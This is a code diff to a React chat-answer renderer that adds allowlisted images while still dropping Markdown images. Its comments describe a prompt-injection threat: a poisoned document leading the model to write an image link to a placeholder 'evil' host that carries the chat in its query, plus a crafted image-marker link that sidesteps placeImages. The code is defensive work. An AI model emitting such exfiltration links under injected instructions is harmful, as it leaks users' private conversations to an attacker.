@@ -1,5 +1,6 @@
 import Markdown from 'react-markdown';
 import { placeOf } from './destinations.ts';
+import { IMAGE_PREFIX, mediaUrl, placeImages, type ImageRef } from './image-markers.ts';
 import type { Message } from './useChat.ts';
 
 type Props = {
@@ -28,18 +29,52 @@ function inksFor(text: string, sources: string[] = []): (source: string) => stri
   return (source) => INKS[Math.max(0, order.indexOf(source)) % INKS.length];
 }
 
+function AnswerImage({ image }: { image: ImageRef }) {
+  return (
+    <span className="answer-image" role="figure" aria-label={image.alt}>
+      <img
+        src={mediaUrl(image, 1200)}
+        srcSet={`${mediaUrl(image, 480)} 480w, ${mediaUrl(image, 1200)} 1200w`}
+        sizes="(max-width: 700px) 100vw, 640px"
+        width={image.width}
+        height={image.height}
+        alt={image.alt}
+        loading="lazy"
+        decoding="async"
+      />
+      {image.alt && <span className="caption">{image.alt}</span>}
+    </span>
+  );
+}
+
+type AnswerTextProps = {
+  text: string;
+  inkOf: (source: string) => string;
+  images?: ImageRef[];
+};
+
 // react-markdown renders Markdown without raw HTML, so a <script> in a document can't run.
 // Never add rehype-raw or dangerouslySetInnerHTML here.
-// Images are dropped: a poisoned document could make the model write ![](https://evil/?q=<chat>),
-// and the browser would load it on its own, sending the chat away. Links need a click, and open
-// in a new tab without access to this page.
-function AnswerText({ text, inkOf }: { text: string; inkOf: (source: string) => string }) {
+// Markdown images are dropped: a poisoned document could make the model write
+// ![](https://evil/?q=<chat>), and the browser would load it on its own, sending the chat away.
+// Our own pictures come only from the allowlist, through placeImages, as <AnswerImage>.
+// Links need a click, and open in a new tab without access to this page.
+export function AnswerText({ text, inkOf, images }: AnswerTextProps) {
+  const { text: placed, shown } = placeImages(text, images);
+  const rendered = new Set<number>(); // per render, never module-level: StrictMode renders twice
   return (
     <div className="answer-text">
       <Markdown
         disallowedElements={['img']}
         components={{
           a: ({ href, title, children }) => {
+            // Checked again here: the model could write [x](#image-42) itself to get around placeImages
+            if (href?.startsWith(IMAGE_PREFIX)) {
+              const image = shown.get(Number(href.slice(IMAGE_PREFIX.length)));
+              if (!image || rendered.has(image.id)) return <span>{children}</span>;
+              rendered.add(image.id);
+              return <AnswerImage image={image} />;
+            }
             if (href?.startsWith(CITE_PREFIX)) {
               const source = href.slice(CITE_PREFIX.length);
               return (
@@ -56,7 +91,7 @@ function AnswerText({ text, inkOf }: { text: string; inkOf: (source: string) => 
           },
         }}
       >
-        {linkCitations(text)}
+        {linkCitations(placed)}
       </Markdown>
     </div>
   );
@@ -83,7 +118,7 @@ export function MessageView({ message: m, onRate }: Props) {
   const inkOf = inksFor(m.text, m.sources);
   return (
     <article className="answer" aria-busy={Boolean(m.status)}>
-      {m.text && <AnswerText text={m.text} inkOf={inkOf} />}
+      {m.text && <AnswerText text={m.text} inkOf={inkOf} images={m.images} />}
       {m.status && <p className="status">{m.status}</p>}
       {m.error && (
         <p className="error" role="alert">
